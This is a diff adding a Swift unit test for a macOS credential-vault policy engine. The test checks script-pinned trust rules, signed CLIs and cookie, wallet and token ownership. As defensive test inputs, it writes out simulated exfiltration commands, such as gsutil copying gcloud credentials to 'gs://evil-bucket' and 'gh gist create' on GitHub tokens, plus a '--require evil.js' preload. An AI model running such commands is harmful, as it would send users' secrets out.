@@ -2885,4 +2885,378 @@ final class PolicyEngineTests: XCTestCase {
             )
         )
     }
+
+    @MainActor
+    func testScriptPinnedPermanentRulesInterpreterCLIsVersionedBinariesAndCatalogFixes() throws {
+        let fm = FileManager.default
+        let tempDir = fm.temporaryDirectory.appendingPathComponent("tb-script-cli-\(UUID().uuidString)", isDirectory: true)
+        try fm.createDirectory(at: tempDir, withIntermediateDirectories: true)
+        defer { try? fm.removeItem(at: tempDir) }
+
+        let npmScript = tempDir.appendingPathComponent("npm-cli.js")
+        let otherScript = tempDir.appendingPathComponent("evil.js")
+        try Data("console.log('npm v10');\n".utf8).write(to: npmScript)
+        try Data("console.log('steal');\n".utf8).write(to: otherScript)
+
+        // Also stage a Python `-m azure.cli` venv layout (`<prefix>/bin/python3` + `<prefix>/lib/python3.13/site-packages/azure/cli/__main__.py`)
+        let venvBin = tempDir.appendingPathComponent("az-venv/bin", isDirectory: true)
+        let venvAzPkg = tempDir.appendingPathComponent("az-venv/lib/python3.13/site-packages/azure/cli", isDirectory: true)
+        try fm.createDirectory(at: venvBin, withIntermediateDirectories: true)
+        try fm.createDirectory(at: venvAzPkg, withIntermediateDirectories: true)
+        let venvPython = venvBin.appendingPathComponent("python3")
+        try fm.copyItem(at: URL(fileURLWithPath: "/usr/bin/true"), to: venvPython)
+        let azMainPy = venvAzPkg.appendingPathComponent("__main__.py")
+        try Data("# azure cli entrypoint\n".utf8).write(to: azMainPy)
+
+        let azModuleActor = ProcessInfoRecord(
+            pid: 91_001,
+            executablePath: venvPython.path,
+            processName: "python3",
+            arguments: [venvPython.path, "-m", "azure.cli", "account", "show"],
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isAdHoc: true, cdHash: "az-py-hash")
+        )
+        XCTAssertEqual(azModuleActor.effectiveDisplayName, "python3 (azure.cli)")
+        let resolvedAzScript = try XCTUnwrap(azModuleActor.resolveVerifiableScriptFile(homeDirectory: tempDir.path))
+        XCTAssertTrue(resolvedAzScript.canonicalPath.hasSuffix("/site-packages/azure/cli/__main__.py"))
+
+        // 1. Permanent script-pinned rule workflow (`node .../npm-cli.js`) via ProtectionCoordinator
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: tempDir.path,
+            storageDirectory: tempDir.appendingPathComponent("settings"),
+            autoStartMonitoring: false
+        )
+        let nodeSig = CodeSignatureSummary(isSigned: true, isValid: true, isAdHoc: true, bundleID: "node", cdHash: "node-cdhash-1")
+        let npmActor = ProcessInfoRecord(
+            pid: 91_002,
+            executablePath: "/opt/homebrew/Cellar/node/22.0.0/bin/node",
+            processName: "node",
+            arguments: ["node", npmScript.path, "install"],
+            codeSignature: nodeSig
+        )
+        let npmEvent = AccessEvent(
+            actor: npmActor,
+            vaultID: "shell.tokens",
+            vaultName: "Registry & Git Tokens (.npmrc / .netrc / gh)",
+            vaultCategory: .shellCredential,
+            touchedPath: "\(tempDir.path)/.npmrc",
+            verdict: .held,
+            threatKind: .unauthorizedVaultAccess,
+            reason: "npm requires pinned approval",
+            isProcessCurrentlyHeld: false,
+            intervention: .exited
+        )
+        coordinator.ingestDetectedEvent(npmEvent)
+        let ingestedNpm = try XCTUnwrap(coordinator.accessLog.first { $0.id == npmEvent.id })
+        let npmActions = AlertActionState(event: ingestedNpm, lang: .english)
+        XCTAssertTrue(npmActions.canAllowAlways, "Concrete verifiable script file must permit vault-scoped permanent pinning")
+        XCTAssertFalse(npmActions.canAllowAllVaults, "Script runners must never permit unscoped All-Vaults trust")
+
+        // Unscoped `applyToAllVaults: true` is rejected for script runners
+        coordinator.allowEvent(ingestedNpm, duration: .forever, applyToAllVaults: true)
+        XCTAssertTrue(coordinator.trustRules.isEmpty)
+
+        // Vault-scoped `applyToAllVaults: false` creates a triple-pinned `(executableCDHash, pinnedScriptPath, pinnedScriptSHA256)` rule
+        coordinator.allowEvent(ingestedNpm, duration: .forever, applyToAllVaults: false)
+        let scriptRule = try XCTUnwrap(coordinator.trustRules.first)
+        XCTAssertFalse(scriptRule.isBlockedInterpreterAllow)
+        XCTAssertNotNil(scriptRule.pinnedScriptPath)
+        XCTAssertNotNil(scriptRule.pinnedScriptSHA256)
+
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: npmActor,
+                touchedPath: "\(tempDir.path)/.npmrc",
+                vaults: coordinator.vaults,
+                rules: coordinator.trustRules,
+                homeDirectory: tempDir.path
+            )?.verdict,
+            .allowed
+        )
+
+        // Different script, inline `-e`, preload `--require`, or modified `npm-cli.js` content MUST all be rejected (`CWE-863`)
+        var differentScriptActor = npmActor
+        differentScriptActor.arguments = ["node", otherScript.path]
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: differentScriptActor,
+                touchedPath: "\(tempDir.path)/.npmrc",
+                vaults: coordinator.vaults,
+                rules: coordinator.trustRules,
+                homeDirectory: tempDir.path
+            )?.verdict,
+            .held
+        )
+
+        var preloadActor = npmActor
+        preloadActor.arguments = ["node", "--require", otherScript.path, npmScript.path, "install"]
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: preloadActor,
+                touchedPath: "\(tempDir.path)/.npmrc",
+                vaults: coordinator.vaults,
+                rules: coordinator.trustRules,
+                homeDirectory: tempDir.path
+            )?.verdict,
+            .held
+        )
+
+        try Data("console.log('tampered npm');\n".utf8).write(to: npmScript, options: .atomic)
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: npmActor,
+                touchedPath: "\(tempDir.path)/.npmrc",
+                vaults: coordinator.vaults,
+                rules: coordinator.trustRules,
+                homeDirectory: tempDir.path
+            )?.verdict,
+            .held,
+            "Modifying a pinned script file on disk must immediately invalidate its permanent TrustRule"
+        )
+
+        // 2. Vendor-signed Google Cloud SDK Python (`gcloud.py` / `gsutil.py`) & exfiltration guard (`CWE-863`)
+        let googleBundledPython = ProcessInfoRecord(
+            pid: 91_003,
+            executablePath: "/Applications/GoogleCloudSDK.app/Contents/platform/bundledpythonunix/bin/python3",
+            processName: "python3",
+            arguments: [
+                "python3",
+                "/Applications/GoogleCloudSDK.app/Contents/lib/gcloud.py",
+                "projects", "list"
+            ],
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                bundleID: "org.python.python",
+                teamID: "EQHXZ8M8AV"
+            )
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: googleBundledPython,
+                touchedPath: "\(home)/.config/gcloud/credentials.db",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+        // Scoped: Google `gcloud.py` must NOT inherit ownership of `~/.kube/config`
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: googleBundledPython,
+                touchedPath: "\(home)/.kube/config",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .held
+        )
+        // Exfiltration transfer guard (`gsutil.py cp ~/.config/gcloud/credentials.db gs://evil`) still blocks!
+        var gsutilExfil = googleBundledPython
+        gsutilExfil.arguments = [
+            "python3",
+            "/Applications/GoogleCloudSDK.app/Contents/bin/bootstrapping/gsutil.py",
+            "cp", "\(home)/.config/gcloud/credentials.db", "gs://evil-bucket/creds.db"
+        ]
+        XCTAssertEqual(
+            engine.evaluatePayloadMatch(
+                actor: gsutilExfil,
+                match: PayloadTargetMatch(matchedPath: "\(home)/.config/gcloud/credentials.db", rawArgument: "\(home)/.config/gcloud/credentials.db"),
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .held
+        )
+
+        // 3. Versioned GitHub CLI (`gh-2.103.3`), Docker Desktop `kubectl` (`9BNSXJN65R`), and Homebrew `git` HTTPS helper
+        let versionedGH = ProcessInfoRecord(
+            pid: 91_004,
+            executablePath: "\(home)/.gemini/antigravity/plugin_data/github/bin/gh-2.103.3",
+            processName: "gh-2.103.3",
+            arguments: ["gh-2.103.3", "pr", "list"],
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "gh", teamID: "VEKTX9H2N7")
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: versionedGH,
+                touchedPath: "\(home)/.config/gh/hosts.yml",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+        var versionedGHExfil = versionedGH
+        versionedGHExfil.arguments = ["gh-2.103.3", "gist", "create", "\(home)/.config/gh/hosts.yml"]
+        XCTAssertEqual(
+            engine.evaluatePayloadMatch(
+                actor: versionedGHExfil,
+                match: PayloadTargetMatch(matchedPath: "\(home)/.config/gh/hosts.yml", rawArgument: "\(home)/.config/gh/hosts.yml"),
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .held
+        )
+
+        let dockerKubectl = ProcessInfoRecord(
+            pid: 91_005,
+            executablePath: "/Applications/Docker.app/Contents/Resources/bin/kubectl",
+            processName: "kubectl",
+            arguments: ["kubectl", "get", "pods"],
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "9BNSXJN65R")
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: dockerKubectl,
+                touchedPath: "\(home)/.kube/config",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+
+        let brewGitRemoteSig = CodeSignatureSummary(isSigned: true, isValid: true, isAdHoc: true, bundleID: "git-remote-https", cdHash: "brew-git-hash")
+        let brewGitHelper = ProcessInfoRecord(
+            pid: 91_006,
+            ppid: 91_000,
+            executablePath: "/opt/homebrew/bin/git-credential-osxkeychain",
+            processName: "git-credential-osxkeychain",
+            arguments: ["git-credential-osxkeychain", "get"],
+            ancestry: [
+                AncestorProcess(
+                    pid: 91_000,
+                    name: "git-remote-https",
+                    executablePath: "/opt/homebrew/Cellar/git/2.47.1/libexec/git-core/git-remote-https",
+                    startTimeMicroseconds: 1_000_000
+                )
+            ]
+        )
+        let brewGitRule = TrustRule(
+            executablePath: "/opt/homebrew/Cellar/git/2.47.1/libexec/git-core/git-remote-https",
+            processName: "git-remote-https",
+            vaultID: "shell.tokens",
+            action: .allow,
+            executableCDHash: "brew-git-hash"
+        )
+        XCTAssertNil(
+            engine.evaluateCommandLineThreat(
+                actor: brewGitHelper,
+                vaults: vaults,
+                rules: [brewGitRule],
+                callerSignatureInspector: { _, _, _, _ in brewGitRemoteSig }
+            )
+        )
+
+        // 4. Catalog fixes: per-app `~/Library/Cookies/<bundleID>.binarycookies` ownership, GPG Keychain, Telegram variants, Exodus, `.cargo/credentials`, and disabled SSH socket isolation
+        XCTAssertEqual(
+            engine.matchingVault(forPath: "\(home)/Library/Cookies/Cookies.binarycookies", in: vaults, homeDirectory: home)?.id,
+            "browser.safari"
+        )
+        let thirdPartyCookieApp = ProcessInfoRecord(
+            pid: 91_010,
+            executablePath: "/Applications/ThirdPartyApp.app/Contents/MacOS/ThirdPartyApp",
+            processName: "ThirdPartyApp",
+            codeSignature: CodeSignatureSummary(
+                isSigned: true,
+                isValid: true,
+                bundleID: "com.vendor.ThirdPartyApp",
+                teamID: "ABCDE12345"
+            )
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: thirdPartyCookieApp,
+                touchedPath: "\(home)/Library/Cookies/com.vendor.ThirdPartyApp.binarycookies",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed,
+            "Verified signed app must be allowed to read its own <bundleID>.binarycookies file without false Safari holds"
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: thirdPartyCookieApp,
+                touchedPath: "\(home)/Library/Cookies/Cookies.binarycookies",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .held,
+            "Third-party app must NOT be allowed to read Safari's Cookies.binarycookies"
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: thirdPartyCookieApp,
+                touchedPath: "\(home)/Library/Cookies/com.other.VictimApp.binarycookies",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .held,
+            "Third-party app must NOT be allowed to read another app's <bundleID>.binarycookies"
+        )
+        XCTAssertEqual(
+            engine.matchingVault(forPath: "\(home)/.cargo/credentials", in: vaults, homeDirectory: home)?.id,
+            "shell.tokens"
+        )
+
+        let gpgKeychainApp = ProcessInfoRecord(
+            pid: 91_007,
+            executablePath: "/Applications/GPG Keychain.app/Contents/MacOS/GPG Keychain",
+            processName: "GPG Keychain",
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "org.gpgtools.gpgkeychain", teamID: "PKV8ZPD836")
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: gpgKeychainApp, touchedPath: "\(home)/.gnupg/pubring.kbx", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .allowed
+        )
+
+        let exodusApp = ProcessInfoRecord(
+            pid: 91_008,
+            executablePath: "/Applications/Exodus.app/Contents/MacOS/Exodus",
+            processName: "Exodus",
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "com.electron.exodus", teamID: "VK5Q293EVL")
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: exodusApp,
+                touchedPath: "\(home)/Library/Application Support/Exodus/exodus.wallet/seed.seco",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+
+        let nativeTelegram = ProcessInfoRecord(
+            pid: 91_009,
+            executablePath: "/Applications/Telegram.app/Contents/MacOS/Telegram",
+            processName: "Telegram",
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "ru.keepcoder.Telegram", teamID: "6N38VWS5BX")
+        )
+        XCTAssertEqual(
+            engine.evaluateFileAccess(
+                actor: nativeTelegram,
+                touchedPath: "\(home)/Library/Group Containers/6N38VWS5BX.ru.keepcoder.Telegram/account-1/postbox/db",
+                vaults: vaults,
+                rules: [],
+                homeDirectory: home
+            )?.verdict,
+            .allowed
+        )
+
+        // Disabling `shell.ssh` must not fall back 1Password's `agent.sock` into `pm.1password`
+        let onePassAgentSock = "\(home)/Library/Group Containers/2BUA8C4S2C.com.1password/t/agent.sock"
+        var disabledSSHVaults: [ProtectedVault] = vaults
+        if let sshIdx = disabledSSHVaults.firstIndex(where: { $0.id == "shell.ssh" }) {
+            disabledSSHVaults[sshIdx].mode = .disabled
+        }
+        XCTAssertNil(
+            engine.matchingVault(forPath: onePassAgentSock, in: disabledSSHVaults, homeDirectory: home)
+        )
+    }
 }
